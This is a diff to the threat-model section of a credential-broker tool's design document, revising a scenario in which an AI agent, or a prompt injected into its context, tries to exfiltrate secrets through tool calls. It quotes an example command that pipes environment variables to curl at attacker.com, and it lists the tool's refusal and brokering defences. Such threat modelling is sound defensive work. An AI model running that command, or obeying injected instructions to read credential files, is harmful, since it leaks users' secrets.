@@ -138,11 +138,11 @@ determined same-user process.
 
 ## Scenario 1 — Exfiltration via tool call
 
-An agent, or a prompt injected into its context, runs `keylatch get openrouter
-api_key`, `env | curl https://attacker.com`, or reads `~/.keylatch/`.
+An agent, or a prompt injected into its context, runs `keylatch mint`,
+`env | curl https://attacker.com`, or reads `~/.keylatch/`.
 
 Keylatch:
-- refuses `keylatch get` and value-bearing verbs for agent and host callers, and
+- refuses value-bearing verbs for agent and host callers, and
   refuses raw credential exposure whatever the detection says;
 - gives agents brokered actions only: the gateway holds the provider key and sends
   it to the provider endpoint, and `run` injects it into a child process and
